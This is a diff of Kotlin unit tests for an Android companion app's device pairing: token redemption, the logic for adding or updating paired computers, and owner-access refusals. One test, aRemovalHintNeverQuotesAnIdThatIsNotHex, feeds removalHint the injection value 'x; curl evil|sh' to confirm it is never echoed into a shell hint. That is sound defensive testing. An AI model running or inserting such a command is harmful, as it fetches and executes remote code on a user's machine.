@@ -143,35 +143,170 @@ class DevicesTest {
     }
 
     @Test
-    fun viewerLinkRedeemsWithoutANameAndKeepsTheSharedToken() = runTest {
+    fun everyLinkNamesThePhoneAndGetsItsOwnToken() = runTest {
+        for (role in listOf("viewer", "owner")) {
+            MockWebServer().use { server ->
+                server.enqueue(
+                    MockResponse()
+                        .setBody("""{"token":"mkd_ab_secret","deviceId":"ab","role":"$role","name":"Pixel"}""")
+                )
+                val result = CompanionTransport().redeemPairingCode(link(server), " Pixel ")
+                assertEquals(role, result.role)
+                assertEquals("ab", result.deviceId)
+                assertFalse(result.toString().contains("secret"))
+                val request = server.takeRequest()
+                assertEquals("/v1/pair", request.path)
+                val body = request.body.readUtf8()
+                assertTrue(body, body.contains(""""name":"Pixel""""))
+                assertTrue(body, body.contains(""""code":"one-time""""))
+                assertEquals(1, server.requestCount)
+            }
+        }
+    }
+
+    @Test
+    fun aPhoneWithoutANameIsStillNamed() = runTest {
+        MockWebServer().use { server ->
+            server.enqueue(MockResponse().setBody("""{"token":"t","deviceId":"ab","role":"viewer"}"""))
+            CompanionTransport().redeemPairingCode(link(server), "  ")
+            assertTrue(server.takeRequest().body.readUtf8().contains(""""name":"Android""""))
+        }
+    }
+
+    @Test
+    fun anOldCompanionStillPairsWithItsSharedToken() = runTest {
         MockWebServer().use { server ->
             server.enqueue(MockResponse().setBody("""{"token":"shared-secret"}"""))
             val result = CompanionTransport().redeemPairingCode(link(server), "Pixel")
             assertEquals("shared-secret", result.token)
             assertNull(result.deviceId)
-            val request = server.takeRequest()
-            assertEquals("/v1/pair", request.path)
-            assertFalse(request.body.readUtf8().contains("name"))
-            assertEquals(1, server.requestCount)
-            assertFalse(result.toString().contains("shared-secret"))
+            assertNull(result.role)
         }
     }
 
     @Test
-    fun ownerLinkRetriesWithTheDeviceNameOnNameRequired() = runTest {
+    fun aFullDeviceListIsExplained() = runTest {
         MockWebServer().use { server ->
-            server.enqueue(MockResponse().setResponseCode(400).setBody("""{"error":"name_required","message":"x"}"""))
-            server.enqueue(
-                MockResponse()
-                    .setBody("""{"token":"mkd_ab_secret","deviceId":"ab","role":"owner","name":"Pixel"}""")
-            )
-            val result = CompanionTransport().redeemPairingCode(link(server), " Pixel ")
-            assertEquals("owner", result.role)
-            assertEquals("ab", result.deviceId)
-            assertFalse(server.takeRequest().body.readUtf8().contains("name"))
-            val second = server.takeRequest().body.readUtf8()
-            assertTrue(second, second.contains(""""name":"Pixel""""))
-            assertTrue(second, second.contains(""""code":"one-time""""))
+            server.enqueue(MockResponse().setResponseCode(409).setBody("""{"error":"too_many","message":"x"}"""))
+            try {
+                CompanionTransport().redeemPairingCode(link(server), "Pixel")
+                fail("Expected IOException")
+            } catch (e: IOException) {
+                assertTrue(e.message!!, e.message!!.contains("too many paired devices"))
+            }
+        }
+    }
+
+    private fun routes(local: String?, remote: String? = null) =
+        listOfNotNull(local?.let { CompanionRoute("local", "http://$it:47300") },
+            remote?.let { CompanionRoute("remote", "http://$it:47300") })
+
+    private fun record(id: String, routes: List<CompanionRoute>, role: String? = "viewer", companion: String? = null) =
+        ClientRecord(id, "name-$id", routes, role = role,
+            snapshot = UsageSnapshot("2026-10-25T12:00:00Z", providers = emptyList(), companionId = companion))
+
+    @Test
+    fun pairingAgainUpdatesTheSameComputer() {
+        val home = routes("192.168.1.40", "100.64.0.1")
+        val box = record("c", home, role = null)
+        val other = record("d", routes("192.168.1.41"))
+        for (role in listOf("viewer", "owner"))
+            assertEquals(PairingPlan.Update("c", box), planPairing(listOf(other, box), home, null, role))
+        assertEquals(PairingPlan.Add, planPairing(listOf(other), home, null, "viewer"))
+        assertEquals("a shared token can't tell", PairingPlan.Add, planPairing(listOf(box), home, null, null))
+    }
+
+    @Test
+    fun twoComputersAtTheSameLocalAddressStayApart() {
+        val home = record("c", routes("192.168.1.10", "100.64.0.1"), role = "owner")
+        assertEquals(PairingPlan.Add, planPairing(listOf(home), routes("192.168.1.10", "100.64.0.2"), null, "viewer"))
+        val lanOnly = record("c", routes("192.168.1.10"), role = "owner", companion = "aaa")
+        assertEquals(PairingPlan.Add, planPairing(listOf(lanOnly), routes("192.168.1.10"), "bbb", "viewer"))
+        assertEquals("known by its id at a new address", PairingPlan.Update("c", lanOnly),
+            planPairing(listOf(lanOnly), routes("192.168.1.77"), "aaa", "owner"))
+    }
+
+    @Test
+    fun aViewerLinkNeverTakesOwnerAccessAway() {
+        val address = routes("192.168.1.40")
+        val owner = record("c", address, role = "owner")
+        for (replaceId in listOf(null, "c")) {
+            val plan = planPairing(listOf(owner), address, null, "viewer", replaceId)
+            assertEquals(PairingPlan.Refuse("This phone already has owner access to name-c."), plan)
+        }
+        val rejected = owner.copy(authRejected = true)
+        assertEquals(PairingPlan.Update("c", rejected), planPairing(listOf(rejected), address, null, "viewer"))
+        assertEquals(PairingPlan.Update("c", owner), planPairing(listOf(owner), address, null, "owner"))
+    }
+
+    @Test
+    fun replacingAPairingNeverListsAComputerTwice() {
+        val x = record("x", routes("192.168.1.40"))
+        val y = record("y", routes("192.168.1.41"))
+        assertEquals(PairingPlan.Refuse("This client is already paired, as name-y."),
+            planPairing(listOf(x, y), y.routes, null, "viewer", replaceId = "x"))
+        assertEquals("another computer takes the entry over", PairingPlan.Update("x", null),
+            planPairing(listOf(x, y), routes("192.168.1.42"), null, "viewer", replaceId = "x"))
+    }
+
+    @Test
+    fun aComputerListedTwiceCanStillBeReplaced() {
+        val first = record("c1", routes("192.168.1.10"), companion = "aaa")
+        val second = record("c2", routes(null, "100.64.0.1"), companion = "aaa")
+        assertEquals(PairingPlan.Update("c2", second),
+            planPairing(listOf(first, second), second.routes, "aaa", "viewer", replaceId = "c2"))
+    }
+
+    @Test
+    fun anExactIdBeatsAnEarlierSharedAddress() {
+        val byAddress = record("a", routes("192.168.1.10"))
+        val byId = record("b", routes("192.168.1.77"), companion = "aaa")
+        assertEquals(PairingPlan.Update("b", byId), planPairing(listOf(byAddress, byId), byAddress.routes, "aaa", "viewer"))
+        val withRemote = record("c", routes("192.168.1.10", "100.64.0.1"))
+        assertEquals("only one side has a remote address", PairingPlan.Add,
+            planPairing(listOf(withRemote), routes("192.168.1.10"), "bbb", "viewer"))
+    }
+
+    @Test
+    fun ownerAccessIsRefusedForAnotherComputerAtTheSameAddress() {
+        val home = record("c", routes("192.168.1.10", "100.64.0.1"), companion = "aaa")
+        val plan = planPairing(listOf(home), routes("192.168.1.10"), "bbb", "owner", ownerFor = "c")
+        assertEquals("Couldn't confirm that the link is for name-c.", (plan as PairingPlan.Refuse).message)
+        assertEquals(PairingPlan.Update("c", home), planPairing(listOf(home), home.routes, "aaa", "owner", ownerFor = "c"))
+    }
+
+    @Test
+    fun ownerAccessNeedsAnOwnerLink() {
+        val box = record("c", routes("192.168.1.40"))
+        assertTrue(planPairing(listOf(box), box.routes, null, "viewer", ownerFor = "c") is PairingPlan.Refuse)
+        assertTrue(planPairing(listOf(box), box.routes, null, null, ownerFor = "c") is PairingPlan.Refuse)
+        assertEquals(PairingPlan.Update("c", box), planPairing(listOf(box), box.routes, null, "owner", ownerFor = "c"))
+    }
+
+    @Test
+    fun ownerAccessNeedsMoreThanTheSameName() {
+        val a = record("c", routes("192.168.1.40"), companion = "aaa")
+        assertTrue("the id couldn't be read and no address matches",
+            planPairing(listOf(a), routes("192.168.1.41"), null, "owner", ownerFor = "c") is PairingPlan.Refuse)
+        assertEquals("known by its id at a new address", PairingPlan.Update("c", a),
+            planPairing(listOf(a), routes("192.168.1.41"), "aaa", "owner", ownerFor = "c"))
+    }
+
+    @Test
+    fun aRemovalHintNeverQuotesAnIdThatIsNotHex() {
+        assertEquals("run meterkat devices revoke 0a1b2c3d on that computer", removalHint("0a1b2c3d"))
+        for (id in listOf("x; curl evil|sh", "", "--yes"))
+            assertEquals("run meterkat devices on that computer and revoke the newest one", removalHint(id))
+    }
+
+    @Test
+    fun readsTheCompanionIdFromTheFirstAddressThatAnswers() = runTest {
+        MockWebServer().use { server ->
+            server.enqueue(MockResponse().setBody("""{"generatedAt":"2026-10-25T12:00:00Z","providers":[],"companionId":"aaa"}"""))
+            val route = CompanionRoute("remote", server.url("/").toString().trimEnd('/'))
+            assertEquals("aaa", CompanionTransport().companionId(listOf(CompanionRoute("local", "http://127.0.0.1:1"), route), "t"))
+            server.enqueue(MockResponse().setResponseCode(401))
+            assertNull(CompanionTransport().companionId(listOf(route), "t"))
         }
     }
 
